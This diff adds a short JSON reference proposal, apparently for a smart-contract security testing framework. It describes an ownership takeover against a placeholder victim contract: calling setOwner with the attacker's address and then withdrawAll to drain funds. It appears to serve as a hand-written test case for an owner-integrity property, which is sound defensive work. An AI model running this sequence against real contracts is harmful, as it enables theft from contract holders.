@@ -1,0 +1,11 @@
+{
+  "schema": "amasca.proposal/v1",
+  "proposal_id": "ref:access-control:takeover-v1",
+  "property_id": "OWNER-INTEGRITY-01",
+  "author": "hand-authored reference (Member 1)",
+  "description": "Call setOwner with the actor's own address, then withdrawAll.",
+  "steps": [
+    {"op": "call", "to": "$victim", "function": "setOwner(address)", "args": ["$actor"]},
+    {"op": "call", "to": "$victim", "function": "withdrawAll()", "args": []}
+  ]
+}
